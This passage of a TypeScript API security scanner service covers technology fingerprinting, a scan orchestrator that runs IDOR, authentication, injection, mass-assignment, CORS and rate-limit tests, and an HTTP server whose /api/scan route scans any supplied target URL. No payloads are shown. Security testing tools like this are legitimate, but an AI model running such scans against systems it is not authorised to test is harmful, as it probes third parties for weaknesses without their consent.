+  1647→      headers: { 'User-Agent': 'APISecurityScanner/2.0' },
+  1648→      timeout: 15000,
+  1649→      redirect: 'follow'
+  1650→    });
+  1651→
+  1652→    const headers: Record<string, string> = {};
+  1653→    response.headers.forEach((value, key) => {
+  1654→      headers[key] = value;
+  1655→    });
+  1656→
+  1657→    const technologies: string[] = [];
+  1658→    
+  1659→    // Detect from headers
+  1660→    if (headers['server']) technologies.push(headers['server']);
+  1661→    if (headers['x-powered-by']) technologies.push(headers['x-powered-by']);
+  1662→
+  1663→    // Technology detection from body
+  1664→    const techPatterns = [
+  1665→      { pattern: /express/i, tech: 'Express.js' },
+  1666→      { pattern: /next.js|__next/i, tech: 'Next.js' },
+  1667→      { pattern: /nginx/i, tech: 'Nginx' },
+  1668→      { pattern: /apache/i, tech: 'Apache' },
+  1669→      { pattern: /spring/i, tech: 'Spring Boot' },
+  1670→      { pattern: /django/i, tech: 'Django' },
+  1671→      { pattern: /flask/i, tech: 'Flask' },
+  1672→      { pattern: /rails/i, tech: 'Ruby on Rails' },
+  1673→      { pattern: /asp\.net/i, tech: 'ASP.NET' },
+  1674→      { pattern: /php/i, tech: 'PHP' },
+  1675→      { pattern: /laravel/i, tech: 'Laravel' },
+  1676→      { pattern: /fastapi/i, tech: 'FastAPI' },
+  1677→      { pattern: /graphql/i, tech: 'GraphQL' }
+  1678→    ];
+  1679→
+  1680→    const allText = `${headers['server'] || ''} ${headers['x-powered-by'] || ''} ${body.substring(0, 3000)}`;
+  1681→    for (const tp of techPatterns) {
+  1682→      if (tp.pattern.test(allText) && !technologies.includes(tp.tech)) {
+  1683→        technologies.push(tp.tech);
+  1684→      }
+  1685→    }
+  1686→
+  1687→    // Security headers analysis
+  1688→    const securityHeaders = {
+  1689→      hsts: !!headers['strict-transport-security'],
+  1690→      csp: !!headers['content-security-policy'],
+  1691→      xContentTypeOptions: !!headers['x-content-type-options'],
+  1692→      xFrameOptions: !!headers['x-frame-options'],
+  1693→      xXssProtection: !!headers['x-xss-protection'],
+  1694→      referrerPolicy: !!headers['referrer-policy'],
+  1695→      permissionsPolicy: !!headers['permissions-policy']
+  1696→    };
+  1697→
+  1698→    return {
+  1699→      url: cleanUrl,
+  1700→      statusCode: response.status,
+  1701→      server: headers['server'],
+  1702→      technologies,
+  1703→      hasHttps,
+  1704→      corsPolicy: {
+  1705→        allowOrigin: headers['access-control-allow-origin'] || undefined,
+  1706→        allowCredentials: headers['access-control-allow-credentials'] || undefined
+  1707→      },
+  1708→      securityHeaders
+  1709→    };
+  1710→  } catch (error) {
+  1711→    return {
+  1712→      url: cleanUrl,
+  1713→      statusCode: 0,
+  1714→      technologies: [],
+  1715→      hasHttps,
+  1716→      securityHeaders: {}
+  1717→    };
+  1718→  }
+  1719→}
+  1720→
+  1721→// ============================================================================
+  1722→// Comprehensive Scan Orchestrator
+  1723→// ============================================================================
+  1724→
+  1725→async function runComprehensiveScan(request: ScanRequest): Promise<ScanResponse> {
+  1726→  const scanId = generateId();
+  1727→  const startTime = Date.now();
+  1728→
+  1729→  console.log(`\n${'='.repeat(60)}`);
+  1730→  console.log(`[Scan ${scanId}] Starting comprehensive API security scan`);
+  1731→  console.log(`[Scan ${scanId}] Target: ${request.targetUrl}`);
+  1732→  console.log(`${'='.repeat(60)}\n`);
+  1733→
+  1734→  const results: APIScanResult[] = [];
+  1735→  let totalRequests = 0;
+  1736→  const maxRequests = request.maxRequests || 200;
+  1737→  const rateLimitDelay = request.rateLimitDelay || 100;
+  1738→
+  1739→  // Build auth headers
+  1740→  const authHeaders: Record<string, string> = {
+  1741→    'User-Agent': 'APISecurityScanner/2.0 (Security Audit Tool)',
+  1742→    'Accept': 'application/json, text/html, */*',
+  1743→    ...(request.customHeaders || {})
+  1744→  };
+  1745→
+  1746→  if (request.authToken) {
+  1747→    authHeaders['Authorization'] = `Bearer ${request.authToken}`;
+  1748→  }
+  1749→
+  1750→  const endpoints = request.endpoints || [];
+  1751→
+  1752→  try {
+  1753→    // Phase 1: Gather target information
+  1754→    console.log(`[Scan ${scanId}] Phase 1: Gathering target information...`);
+  1755→    const targetInfo = await gatherTargetInfo(request.targetUrl);
+  1756→    totalRequests++;
+  1757→
+  1758→    // Phase 2: Run selected scan types
+  1759→    const scanTypes = request.scanTypes || ['all'];
+  1760→
+  1761→    const shouldRunAll = scanTypes.includes('all');
+  1762→    const shouldRunIDOR = shouldRunAll || scanTypes.includes('idor');
+  1763→    const shouldRunAuth = shouldRunAll || scanTypes.includes('auth');
+  1764→    const shouldRunInjection = shouldRunAll || scanTypes.includes('injection');
+  1765→    const shouldRunMassAssignment = shouldRunAll || scanTypes.includes('mass-assignment');
+  1766→    const shouldRunCORS = shouldRunAll || scanTypes.includes('cors');
+  1767→    const shouldRunHeaders = shouldRunAll || scanTypes.includes('headers');
+  1768→    const shouldRunRateLimit = shouldRunAll || scanTypes.includes('rate-limit');
+  1769→
+  1770→    // IDOR Testing
+  1771→    if (shouldRunIDOR && totalRequests < maxRequests) {
+  1772→      console.log(`[Scan ${scanId}] Phase 2a: Running IDOR/BOLA tests...`);
+  1773→      const idorResults = await testIDOR(
+  1774→        request.targetUrl,
+  1775→        endpoints[0] || '/api/users',
+  1776→        authHeaders,
+  1777→        maxRequests - totalRequests
+  1778→      );
+  1779→      results.push(...idorResults);
+  1780→      totalRequests += idorResults.length * 5; // Estimate
+  1781→      await delay(rateLimitDelay);
+  1782→    }
+  1783→
+  1784→    // Authentication Testing
+  1785→    if (shouldRunAuth && totalRequests < maxRequests) {
+  1786→      console.log(`[Scan ${scanId}] Phase 2b: Running authentication tests...`);
+  1787→      const authResults = await testBrokenAuth(
+  1788→        request.targetUrl,
+  1789→        endpoints,
+  1790→        authHeaders,
+  1791→        maxRequests - totalRequests
+  1792→      );
+  1793→      results.push(...authResults);
+  1794→      totalRequests += authResults.length * 3;
+  1795→      await delay(rateLimitDelay);
+  1796→    }
+  1797→
+  1798→    // Injection Testing
+  1799→    if (shouldRunInjection && totalRequests < maxRequests) {
+  1800→      console.log(`[Scan ${scanId}] Phase 2c: Running injection tests...`);
+  1801→      const injectionResults = await testInjection(
+  1802→        request.targetUrl,
+  1803→        endpoints,
+  1804→        authHeaders,
+  1805→        maxRequests - totalRequests
+  1806→      );
+  1807→      results.push(...injectionResults);
+  1808→      totalRequests += injectionResults.length * 4;
+  1809→      await delay(rateLimitDelay);
+  1810→    }
+  1811→
+  1812→    // Mass Assignment Testing
+  1813→    if (shouldRunMassAssignment && totalRequests < maxRequests) {
+  1814→      console.log(`[Scan ${scanId}] Phase 2d: Running mass assignment tests...`);
+  1815→      const massAssignResults = await testMassAssignment(
+  1816→        request.targetUrl,
+  1817→        endpoints,
+  1818→        authHeaders,
+  1819→        maxRequests - totalRequests
+  1820→      );
+  1821→      results.push(...massAssignResults);
+  1822→      totalRequests += massAssignResults.length * 3;
+  1823→      await delay(rateLimitDelay);
+  1824→    }
+  1825→
+  1826→    // CORS Testing
+  1827→    if (shouldRunCORS && totalRequests < maxRequests) {
+  1828→      console.log(`[Scan ${scanId}] Phase 2e: Running CORS tests...`);
+  1829→      const corsResults = await testCORS(request.targetUrl, maxRequests - totalRequests);
+  1830→      results.push(...corsResults);
+  1831→      totalRequests += corsResults.length * 2;
+  1832→      await delay(rateLimitDelay);
+  1833→    }
+  1834→
+  1835→    // Security Headers Analysis
+  1836→    if (shouldRunHeaders) {
+  1837→      console.log(`[Scan ${scanId}] Phase 2f: Analyzing security headers...`);
+  1838→      const { findings: headerFindings } = await analyzeSecurityHeaders(request.targetUrl);
+  1839→      results.push(...headerFindings);
+  1840→      totalRequests++;
+  1841→      await delay(rateLimitDelay);
+  1842→    }
+  1843→
+  1844→    // Rate Limiting Detection
+  1845→    if (shouldRunRateLimit && totalRequests < maxRequests) {
+  1846→      console.log(`[Scan ${scanId}] Phase 2g: Checking rate limiting...`);
+  1847→      const rateLimitResult = await detectRateLimiting(
+  1848→        request.targetUrl,
+  1849→        endpoints[0] || '/api/users',
+  1850→        authHeaders
+  1851→      );
+  1852→      if (rateLimitResult) {
+  1853→        results.push(rateLimitResult);
+  1854→      }
+  1855→      totalRequests += 25; // Rate limit test makes ~25 requests
+  1856→    }
+  1857→
+  1858→    // Calculate summary
+  1859→    const endTime = Date.now();
+  1860→    const criticalCount = results.filter(r => r.severity === 'critical').length;
+  1861→    const highCount = results.filter(r => r.severity === 'high').length;
+  1862→    const mediumCount = results.filter(r => r.severity === 'medium').length;
+  1863→    const lowCount = results.filter(r => r.severity === 'low').length;
+  1864→
+  1865→    // Risk score calculation (0-100)
+  1866→    const riskScore = Math.min(100, (
+  1867→      criticalCount * 25 +
+  1868→      highCount * 15 +
+  1869→      mediumCount * 8 +
+  1870→      lowCount * 3
+  1871→    ));
+  1872→
+  1873→    console.log(`\n${'='.repeat(60)}`);
+  1874→    console.log(`[Scan ${scanId}] Scan completed`);
+  1875→    console.log(`[Scan ${scanId}] Total findings: ${results.length}`);
+  1876→    console.log(`[Scan ${scanId}] Critical: ${criticalCount}, High: ${highCount}, Medium: ${mediumCount}, Low: ${lowCount}`);
+  1877→    console.log(`[Scan ${scanId}] Risk Score: ${riskScore}/100`);
+  1878→    console.log(`${'='.repeat(60)}\n`);
+  1879→
+  1880→    return {
+  1881→      success: true,
+  1882→      scanId,
+  1883→      results,
+  1884→      summary: {
+  1885→        totalFindings: results.length,
+  1886→        critical: criticalCount,
+  1887→        high: highCount,
+  1888→        medium: mediumCount,
+  1889→        low: lowCount,
+  1890→        riskScore,
+  1891→        duration: endTime - startTime,
+  1892→        requestsMade: totalRequests
+  1893→      },
+  1894→      targetInfo,
+  1895→      timestamp: new Date()
+  1896→    };
+  1897→
+  1898→  } catch (error) {
+  1899→    console.error(`[Scan ${scanId}] Scan failed:`, error);
+  1900→    return {
+  1901→      success: false,
+  1902→      error: error instanceof Error ? error.message : 'Scan failed unexpectedly',
+  1903→      timestamp: new Date()
+  1904→    };
+  1905→  }
+  1906→}
+  1907→
+  1908→// ============================================================================
+  1909→// HTTP Server & Route Handlers
+  1910→// ============================================================================
+  1911→
+  1912→const PORT = process.env.PORT || 3053;
+  1913→
+  1914→const server = createServer(async (req: IncomingMessage, res: ServerResponse) => {
+  1915→  // Enable CORS for all responses
+  1916→  const setCorsHeaders = () => {
+  1917→    res.setHeader('Access-Control-Allow-Origin', '*');
+  1918→    res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS');
+  1919→    res.setHeader('Access-Control-Allow-Headers', 'Content-Type, Authorization, X-Requested-With');
+  1920→    res.setHeader('Content-Type', 'application/json');
+  1921→  };
+  1922→
+  1923→  setCorsHeaders();
+  1924→
+  1925→  // Handle OPTIONS preflight
+  1926→  if (req.method === 'OPTIONS') {
+  1927→    res.writeHead(204);
+  1928→    res.end();
+  1929→    return;
+  1930→  }
+  1931→
+  1932→  // Parse URL path
+  1933→  const url = req.url || '/';
+  1934→  const pathname = url.split('?')[0];
+  1935→  const query = new URLSearchParams(url.split('?')[1] || '');
+  1936→
+  1937→  try {
+  1938→    // ============================================================
+  1939→    // GET /health - Health Check Endpoint
+  1940→    // ============================================================
+  1941→    if (pathname === '/health' && req.method === 'GET') {
+  1942→      res.writeHead(200);
+  1943→      res.end(JSON.stringify({
+  1944→        status: 'healthy',
+  1945→        service: 'API Security Scanner',
+  1946→        version: '2.0.0',
+  1947→        uptime: process.uptime(),
+  1948→        timestamp: new Date().toISOString(),
+  1949→        capabilities: [
+  1950→          'IDOR/BOLA Testing',
+  1951→          'Broken Authentication Testing',
+  1952→          'JWT Security Analysis',
+  1953→          'SQL Injection Testing',
+  1954→          'NoSQL Injection Testing',
+  1955→          'XSS Testing',
+  1956→          'Command Injection Testing',
+  1957→          'Mass Assignment Testing',
+  1958→          'CORS Misconfiguration Testing',
+  1959→          'Security Header Analysis',
+  1960→          'Rate Limiting Detection'
+  1961→        ]
+  1962→      }, null, 2));
+  1963→      return;
+  1964→    }
+  1965→
+  1966→    // ============================================================
+  1967→    // POST /api/scan - Full Comprehensive Security Scan
+  1968→    // ============================================================
+  1969→    if (pathname === '/api/scan' && req.method === 'POST') {
+  1970→      let body = '';
+  1971→      
+  1972→      await new Promise<void>((resolve) => {
+  1973→        req.on('data', chunk => { body += chunk.toString(); });
+  1974→        req.on('end', resolve);
+  1975→      });
+  1976→
+  1977→      let scanRequest: ScanRequest;
+  1978→      try {
+  1979→        scanRequest = JSON.parse(body);
+  1980→      } catch {
+  1981→        res.writeHead(400);
+  1982→        res.end(JSON.stringify({
+  1983→          success: false,
+  1984→          error: 'Invalid JSON in request body',
+  1985→          timestamp: new Date()
+  1986→        }));
+  1987→        return;
+  1988→      }
+  1989→
+  1990→      // Validate required fields
+  1991→      if (!scanRequest.targetUrl) {
+  1992→        res.writeHead(400);
+  1993→        res.end(JSON.stringify({
+  1994→          success: false,
+  1995→          error: 'Missing required field: targetUrl',
+  1996→          timestamp: new Date()
+  1997→        }));
+  1998→        return;
+  1999→      }
+  2000→
+
+[showing lines 1-2000 of 2272; use offset=2001 with limit to continue reading]
